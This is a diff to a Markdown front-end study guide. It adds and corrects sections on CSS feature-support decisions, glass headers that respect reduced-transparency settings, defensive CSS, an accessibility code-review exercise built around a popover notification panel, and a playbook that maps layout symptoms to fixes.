+Default to a near-opaque `#0f172af5` bar and drop alpha to `0.68` + `blur(14px)` only inside `@supports`. Then switch back to solid when the user asks for less transparency. Write the query with `reduce`, not with `no-preference`: at the end of 2026 only Chromium browsers know this media feature, and an unknown feature never matches, so `no-preference` would remove the glass effect from every Safari and Firefox user.
 
 ```html
 <header class="glass-nav">
@@ -10168,12 +11596,17 @@ Default to a near-opaque `#0f172af5` bar, and drop alpha to `0.68` + `blur(14px)
     border-bottom: 1px solid rgb(255 255 255 / 0.08);
 }
 
-@media (prefers-reduced-transparency: no-preference) {
-    @supports (backdrop-filter: blur(14px)) {
-        .glass-nav {
-            background: rgb(15 23 42 / 0.68);
-            backdrop-filter: blur(14px) saturate(140%);
-        }
+@supports (backdrop-filter: blur(14px)) {
+    .glass-nav {
+        background: rgb(15 23 42 / 0.68);
+        backdrop-filter: blur(14px) saturate(140%);
+    }
+}
+
+@media (prefers-reduced-transparency: reduce) {
+    .glass-nav {
+        background: rgb(15 23 42 / 0.96);
+        backdrop-filter: none;
     }
 }
 ```
@@ -10285,6 +11718,46 @@ function buildSnapshotPlan(viewports) {
 console.log(buildSnapshotPlan([375, 1280]).length); // 6 (covers mobile/desktop x dark/light/200%-zoom!)
 ```
 
+4. "Can We Use This Feature?" Decide for Four Requests
+
+```text
+Scenario: It is December 2026. You support the last two years of browsers. The design team wants:
+  1. Tooltips placed with CSS anchor positioning.
+  2. A styled dropdown with flags, built with appearance: base-select.
+  3. A masonry photo wall with display: grid-lanes.
+  4. An accordion that animates to its real height with interpolate-size.
+For each one: use it, use it with a fallback, or do not use it? What will a user of an old browser see?
+```
+
+#### 1. Baseline: "It Works in My Browser" or "Wait Until Everyone Has It" **Both Answers Are Wrong**
+
+The first answer breaks the page for some users. The second one means shipping and maintaining libraries for years for effects that are only decoration.
+
+```javascript
+// The naive rule: one missing browser means "no"
+const support = { chrome: true, safari: true, firefox: false };
+console.log(Object.values(support).every(Boolean) ? "use" : "never"); // never
+```
+
+#### 2. Optimal: Ask What Happens Without the Feature **Four Separate Decisions**
+
+1. **Anchor positioning: use it with a fallback.** The feature is new in Baseline, so older browsers are in your range. Inside `@supports (anchor-name: --a)` place the tooltip exactly; outside, show it centered or in the normal flow. The text must be readable in both cases.
+2. **Customizable select: use it.** Firefox users get the native select with the same options and the same submitted value. Nothing is lost except the look. Do not add a library for them.
+3. **Grid lanes: use it only as an extra.** Almost nobody has it today. The fallback, a normal grid, is what most users will see, so design that version first and accept it.
+4. **`interpolate-size`: use it, or use the grid `0fr` trick.** Without support the panel opens at once, which is fully usable. If the motion is important to the brand, take the grid technique, which works everywhere.
+
+```css
+.tooltip { position: fixed; inset-block-end: 1rem; inset-inline: 1rem; } /* old browsers: bar at the bottom */
+
+@supports (anchor-name: --a) {
+    .tooltip {
+        inset: auto;
+        position-area: block-start center;
+        position-try-fallbacks: flip-block;
+    }
+}
+```
+
 ---
 
 <a id="44-defensive-css-and-anti-patterns"></a>
@@ -10360,6 +11833,16 @@ console.log(
 > **Tip**
 >
 > Subtle spec difference worth memorizing for interviews: **`overflow-wrap: break-word`** wraps long unbreakable tokens *without* lowering the element's `min-content` intrinsic width to 1 character, whereas **`overflow-wrap: anywhere`** sets `min-content` down to a single character (which can crush table columns or `auto` grid tracks to 1 letter wide!).
+
+#### More Defensive One-Liners
+
+1. **`justify-content: safe center`:** Centered content does not lose its beginning when it overflows (Topic 12).
+2. **`img { font-style: italic; background: #e2e8f0; }`:** The `alt` text of a broken image looks different from normal text and stays visible.
+3. **`:where(h1, h2, h3):target { scroll-margin-block-start: 6rem; }`:** Hash links do not hide the heading under a sticky header.
+4. **`table { font-variant-numeric: tabular-nums; }`** and `td { overflow-wrap: anywhere; }` only on columns with IDs or URLs.
+5. **`button { touch-action: manipulation; }`:** Turns off double-tap zoom on controls that users press quickly, for example a counter.
+6. **`min-inline-size: 24px; min-block-size: 24px`** on every icon button, for the WCAG 2.2 target size.
+7. **`dialog { max-block-size: 100dvh; overflow: auto; }`:** A long dialog stays reachable on a small screen or at 400% zoom.
 
 ### Questions
 
@@ -10614,11 +12097,11 @@ console.log(
 ```
 
 - **Strength — Zero fragile coupling between page layout and reusable cards.** Redesigning the sidebar width from `240px` to `320px` automatically triggers `@container` breakpoints on cards inside `<main>` without touching a single media query!
-- **Weakness — Putting `container-type: inline-size` AND `grid-row: span 3; grid-template-rows: subgrid` on the *exact same element* disables `subgrid`!** Because `inline-size` containment creates an independent formatting context (`contain: layout`), a query container cannot simultaneously share `subgrid` tracks with its parent! Solution: use `subgrid` when cross-card row track alignment is primary, OR put `@container` on an inner body wrapper inside the subgridded card!
+- **Weakness — Putting `container-type: inline-size` AND `grid-row: span 3; grid-template-rows: subgrid` on the *exact same element* disables `subgrid`!** A query container starts an independent formatting context, and such a box cannot share row tracks with its parent: `subgrid` silently computes to `none`. Solution: use `subgrid` when cross-card row track alignment is primary, OR put `@container` on an inner body wrapper inside the subgridded card!
 
 > **Warning**
 >
-> Memorize that subtle interaction rule: **`container-type: inline-size` implies `contain: layout`, which prevents that same element from acting as a `subgrid` of its parent!** If a card uses `grid-template-rows: subgrid` across `[header, body, footer]`, place `container-type: inline-size` on `.card-body` (inside row 2) rather than on `.card` itself!
+> Memorize that subtle interaction rule: **`container-type: inline-size` creates an independent formatting context, which prevents that same element from acting as a `subgrid` of its parent!** If a card uses `grid-template-rows: subgrid` across `[header, body, footer]`, place `container-type: inline-size` on `.card-body` (inside row 2) rather than on `.card` itself!
 
 ### Questions
 
@@ -10757,9 +12240,9 @@ Scenario: You want `.metric-card` to align its `[header, body, footer]` rows acr
 Bug: Putting `container-type: inline-size` directly on `.metric-card` disables `subgrid` row alignment! Architect the 2-element hierarchy so BOTH `subgrid` AND `@container` work simultaneously!
 ```
 
-#### 1. Baseline: `subgrid` + `container-type: inline-size` on Same `.metric-card` **`subgrid` Disabled by Layout Containment!**
+#### 1. Baseline: `subgrid` + `container-type: inline-size` on Same `.metric-card` **`subgrid` Is Ignored**
 
-`container-type: inline-size` implies `contain: layout`, forcing `.metric-card` into an independent formatting context that **cannot** share parent subgrid tracks!
+`container-type: inline-size` turns `.metric-card` into an independent formatting context that **cannot** share parent subgrid tracks! DevTools shows `grid-template-rows: none` as the computed value.
 
 ```html
 <article class="metric-card-conflict">
@@ -10774,7 +12257,7 @@ Bug: Putting `container-type: inline-size` directly on `.metric-card` disables `
     display: grid;
     grid-row: span 3;
     grid-template-rows: subgrid;
-    container-type: inline-size; /* CONFLICT: contain: layout cancels subgrid! */
+    container-type: inline-size; /* CONFLICT: independent formatting context cancels subgrid! */
 }
 ```
 
@@ -10818,9 +12301,9 @@ Keep `.metric-card` free of containment so `[header, .card-body, footer]` lock o
 Scenario: Each `.metric-card` header has a `"Configure"` menu opening a collision-aware Top-Layer `[popover]` (with `anchor-scope` so 12 cards don't collide!), including an item that triggers a native `<dialog>` modal with smooth `@starting-style` fade.
 ```
 
-#### 1. Baseline: `position: absolute` Menu Clipped by Card Containment **Clipped Inside `.card-body` Containment!**
+#### 1. Baseline: `position: absolute` Menu Clipped by the Card **Clipped by `overflow` or `contain: paint`**
 
-Because `@container` / `contain: paint` clips overflowing children, non-Top-Layer absolute menus get sliced off at the card edge.
+A card with rounded corners often has `overflow: clip`, and `contain: paint` or `content-visibility: auto` clip as well. A non-Top-Layer absolute menu gets sliced off at the card edge.
 
 ```css
 .menu-trapped {
@@ -10875,6 +12358,92 @@ Because `@container` / `contain: paint` clips overflowing children, non-Top-Laye
 }
 ```
 
+4. Code Review: Find Eight Problems in 30 Lines
+
+```text
+A pull request adds a notification panel. Every line "works" in the author's browser.
+List the problems, say who is affected, and write the corrected version.
+```
+
+#### 1. Baseline: The Submitted Code **Eight Problems**
+
+```html
+<div class="header">
+    <div class="bell" onclick="toggle()"><svg viewBox="0 0 24 24"><path d="M12 3v18" /></svg></div>
+    <div id="panel" class="panel">
+        <h4>Notifications</h4>
+        <div class="item"><a href="#" onclick="open(1)">Deploy finished</a> <img src="/x.png" onclick="remove(1)"></div>
+    </div>
+</div>
+```
+
+```css
+#panel {
+    position: absolute;
+    z-index: 99999;
+    left: 0;
+    width: 400px;
+    height: 100vh;
+    opacity: 0;
+    transition: all 300ms;
+}
+#panel.open { opacity: 1; }
+.bell:focus { outline: none; }
+```
+
+#### 2. Optimal: Native Elements First, Then a Few Lines of CSS **All Eight Fixed**
+
+1. `<div onclick>` cannot be reached with the keyboard and has no role. Use `<button>`.
+2. The icon has no accessible name. Add `aria-label`.
+3. With `opacity: 0` the closed panel still takes clicks and `Tab` stops. Use `popover`, which really hides it.
+4. `z-index: 99999` depends on every ancestor. The Top Layer does not.
+5. `width: 400px` and `height: 100vh` overflow on a phone. Use `min()` and `dvh`.
+6. `href="#"` is not a link. Use a real URL, and a `<button>` for "remove".
+7. The heading jumps to `<h4>`, and the items are not a list. Use the correct level and `<ul>`.
+8. The ID selector and `transition: all` make later changes hard. `outline: none` removes the focus ring.
+
+```html
+<button class="bell" type="button" popovertarget="notifications" aria-label="Notifications, 1 new">
+    <svg viewBox="0 0 24 24" width="24" height="24" aria-hidden="true"><path d="M12 3v18" /></svg>
+</button>
+
+<section id="notifications" class="panel" popover aria-labelledby="notifications-title">
+    <h2 id="notifications-title">Notifications</h2>
+    <ul role="list">
+        <li>
+            <a href="/deploys/1">Deploy finished</a>
+            <button type="button" aria-label="Remove: Deploy finished">Remove</button>
+        </li>
+    </ul>
+</section>
+```
+
+```css
+.bell {
+    min-inline-size: 44px;
+    min-block-size: 44px;
+}
+.panel {
+    position-area: block-end span-inline-start;
+    inline-size: min(25rem, 100vw - 2rem);
+    max-block-size: calc(100dvh - 6rem);
+    overflow-y: auto;
+    overscroll-behavior: contain;
+}
+@media (prefers-reduced-motion: no-preference) {
+    .panel {
+        opacity: 0;
+        transition: opacity 150ms ease, display 150ms allow-discrete, overlay 150ms allow-discrete;
+    }
+    .panel:popover-open {
+        opacity: 1;
+        @starting-style {
+            opacity: 0;
+        }
+    }
+}
+```
+
 ---
 
 <a id="46-cheat-sheet"></a>
@@ -10908,7 +12477,7 @@ Keep these high-frequency formulas, precedence ladders, and defensive resets at 
 
 1. **Universal Box & Media Reset:** `*, *::before, *::after { box-sizing: border-box; }` + `img, svg, video, canvas { display: block; max-inline-size: 100%; }` (eliminates the `4px` inline baseline descender gap!).
 2. **Margin Collapse Containment:** Vertical margins collapse (`max(M1, M2)`) only in normal block flow; contain parent/child margin leaks cleanly with **`display: flow-root`** (zero clipping!).
-3. **Fluid Zoom-Safe Sizing:** `clamp(1.5rem, 2.5vw + 1rem, 3rem)` (always mix `rem` with `vw` so `200%` browser zoom works!); use `100dvh` (`100vh` fallback) for mobile full-height shells; use `overflow-x: clip` instead of `overflow: hidden` so `position: sticky` (with `align-self: start`) keeps working!
+3. **Fluid Zoom-Safe Sizing:** `clamp(1.5rem, 2.5vw + 1rem, 3rem)` (always mix `rem` with `vw`, and keep max ≤ `2.5 ×` min, so zoom can reach `200%` text size!); use `100dvh` (`100vh` fallback) for mobile full-height shells; use `overflow-x: clip` instead of `overflow: hidden` so `position: sticky` (with `align-self: start`) keeps working!
 4. **Flexbox Math & Blowout Fix:** `flex: 1` = `1 1 0%` (equal widths); negative overflow shrinks weighted by `flex-shrink × flex-basis`; always add **`min-inline-size: 0`** on flex text wrappers so `text-overflow: ellipsis` works, and `flex-shrink: 0` on icons!
 5. **CSS Grid Recipes:** Primary content column = **`minmax(0, 1fr)`** (plain `1fr` = `minmax(auto, 1fr)` and blows out on `<pre>`!); zero-media-query grid = **`repeat(auto-fit, minmax(min(100%, 16rem), 1fr))`** (`auto-fit` collapses empty tracks; `auto-fill` keeps empty slots); cross-card row alignment = `grid-row: span 3; grid-template-rows: subgrid`.
 6. **Container Queries & Top Layer:** Put `container: card / inline-size` on the **outer slot** (containers cannot query themselves, and cannot be `subgrid` on the same node!); promote `<dialog>` (`showModal()`) and `[popover]` to the **Top Layer**, tethered via `anchor-name` + `position-anchor` + `position-try-fallbacks: flip-block` (with `margin: 0` reset and `anchor-scope` inside lists); seal local `z-index: -1` flourishes with **`isolation: isolate`**.
@@ -10920,6 +12489,19 @@ Keep these high-frequency formulas, precedence ladders, and defensive resets at 
 3. **Typography:** Always declare **unitless `line-height`** (`1.5–1.7` body, `1.15` headings), `max-inline-size: 65ch` prose measure, `text-wrap: balance` on headings, `font-weight: 100 900` range in variable `@font-face`, and `font-variant-numeric: tabular-nums` on live numbers.
 4. **120fps Performance & Forced-Colors:** Animate **`transform` and `opacity`** (use `@starting-style` + `display/overlay allow-discrete` for `<dialog>`/`[popover]` fades, and **FLIP** / **View Transitions** for layout reorders); skip off-screen rendering via **`content-visibility: auto; contain-intrinsic-size: auto 400px`**; use **`outline: 2px solid transparent`** and **`border: 1px solid transparent`** so Windows High Contrast (`forced-colors: active`) stays 100% visible!
 
+#### 5. Modern Replacements for JavaScript and Old Hacks
+
+1. **Open a modal without a script:** `<button commandfor="d" command="show-modal">` + `<dialog id="d" closedby="any">`. Reset `returnValue` before each `showModal()` call in a script.
+2. **Menu below its button:** `popovertarget` + `position-area: block-end span-inline-start` (the button is the implicit anchor). With `anchor()` insets, first write `inset: auto; margin: 0`.
+3. **Animate to the real height:** `grid-template-rows: 0fr` to `1fr`; in Chromium also `interpolate-size: allow-keywords`.
+4. **Growing text field:** `field-sizing: content` with `min-` and `max-block-size`.
+5. **Fluid text that can reach 200%:** `clamp(min, vw + rem, max)` with `max <= 2.5 × min`.
+6. **Caption as wide as its image:** `figure { inline-size: fit-content }` + `figcaption { contain: inline-size }`.
+7. **Centered row that may overflow:** `justify-content: safe center`.
+8. **Carousel:** `overflow-x: auto; scroll-snap-type: x mandatory` + `scroll-snap-align: start`.
+9. **`pattern` attribute:** compiled with the `v` flag, so write `\-` for a hyphen inside `[...]`.
+10. **Strict CSP:** `style="--x: 1"` in HTML is blocked; `el.style.setProperty()` is allowed.
+
 ---
 
 <a id="47-pattern-recognition-playbook"></a>
@@ -10928,14 +12510,14 @@ Keep these high-frequency formulas, precedence ladders, and defensive resets at 
 
 ### Theory
 
-- **Decision Rules** `22 Production Symptom -> Fix Mappings` <!-- great -->
+- **Decision Rules** `31 Production Symptom -> Fix Mappings` <!-- great -->
 - **Goal** `Zero Trial-and-Error Guessing` <!-- great -->
 
 When you hit a layout, accessibility, cascade, or rendering problem in production or an interview, match the symptom directly to its exact platform primitive:
 
 1. **When a flex child with `text-overflow: ellipsis` or `<pre>` refuses to shrink and blows out the card** → Reach for **`min-inline-size: 0` (`min-width: 0`)** on the flex item (or **`minmax(0, 1fr)`** on the CSS Grid column) because Flex and `1fr` Grid tracks default their minimum floor to `min-content` (`auto`).
 2. **When `position: sticky; top: 16px` scrolls right off the screen** → Check two culprits: replace any ancestor `overflow: hidden` with **`overflow: clip`** (which clips without creating a scroll container), and add **`align-self: start`** so a Grid/Flex sidebar isn't already stretched `100%` as tall as its track.
-3. **When `z-index: 99999` still renders underneath a neighbor card with `z-index: 1`** → An ancestor has `transform`, `opacity < 1`, `filter`, or `contain`, trapping your child inside a lower **Stacking Context** — promote menus/modals to the browser **Top Layer** (`<dialog>` / `[popover]` + CSS Anchor Positioning) or remove the ancestor's lingering `transform` (`animation-fill-mode: forwards` trap!).
+3. **When `z-index: 99999` still renders underneath a neighbor card with `z-index: 1`** → An ancestor has `transform`, `opacity < 1`, `filter`, or `contain`, trapping your child inside a lower **Stacking Context** — promote menus/modals to the browser **Top Layer** (`<dialog>` / `[popover]` + CSS Anchor Positioning) or remove the ancestor's lingering `transform` or `forwards` animation.
 4. **When a decorative `::before { z-index: -1 }` vanishes behind the parent card's opaque background** → Add **`isolation: isolate`** on the heading/button so `z-index: -1` stops cleanly above the parent surface without polluting global `z-index` numbers.
 5. **When a reusable card component must look stacked in a narrow sidebar and horizontal in a wide main column on the same desktop screen** → Reach for **Container Queries** (`container: slot / inline-size` on the outer wrapper + `@container slot (inline-size >= 24rem)` + `cqi` units), never viewport `@media`.
 6. **When three sibling cards in a grid row have 1-line vs 3-line titles and their inner descriptions/footers look jagged** → Reach for **`grid-row: span 3; display: grid; grid-template-rows: subgrid`** on `.card` (and put any `container-type: inline-size` on `.card-body` inside, never on the `subgrid` element itself!).
@@ -10955,6 +12537,15 @@ When you hit a layout, accessibility, cascade, or rendering problem in productio
 20. **When building a multi-hue status badge palette that fails WCAG contrast on yellow or blue** → Replace `hsl()` with perceptual **`oklch(L C var(--hue))`** + **`color-mix(in oklch, ...)`** + **`light-dark()`**.
 21. **When a custom composite widget (Tabs, Toolbar, Menu) forces keyboard users to press `Tab` 15 times** → Implement **Roving `tabindex`** (`tabindex="0"` on the 1 active item, `tabindex="-1"` on siblings, cycled via `ArrowLeft`/`ArrowRight`/`Home`/`End`).
 22. **When custom focus rings (`box-shadow`) and borderless cards vanish in Windows High Contrast Mode (`forced-colors: active`)** → Replace `outline: none` with **`outline: 2px solid transparent`** and give borderless surfaces **`border: 1px solid transparent`**.
+23. **When a popover appears in the middle of the screen or far away from its button** → Use **`position-area`**, or reset **`inset: auto; margin: 0`** before you use `anchor()`. The browser centers popovers by default.
+24. **When a `position: fixed` element is placed relative to a card instead of the screen** → Look for `transform`, `filter`, `perspective` or `contain` on an ancestor, or move the element to the **Top Layer**.
+25. **When the first item of a centered, scrollable row is cut off** → Write **`justify-content: safe center`**.
+26. **When a media query has no effect** → Check the viewport `<meta>` tag, then the order (the default rule must come **before** the query), then look for `var()` inside the query.
+27. **When an accordion closes with a delay** → Replace the `max-height` guess with **`grid-template-rows: 0fr → 1fr`** or `interpolate-size`.
+28. **When a thumbnail downloads a huge file** → Add **`sizes`** (or `sizes="auto"` for lazy images); without it the browser assumes `100vw`.
+29. **When a form accepts values that `pattern` should reject** → Open the console: an unescaped `-` inside `[...]` makes the pattern invalid under the **`v`** flag, and the browser then skips the check.
+30. **When inline `style` values disappear after a security change** → The new **`style-src`** blocks `style` attributes. Use `el.style.setProperty()`, typed `attr()` or `style-src-attr`.
+31. **When you must decide whether a new feature is safe** → Look up its **Baseline** status and ask what the page looks like without it (Topic 43).
 
 ---
 
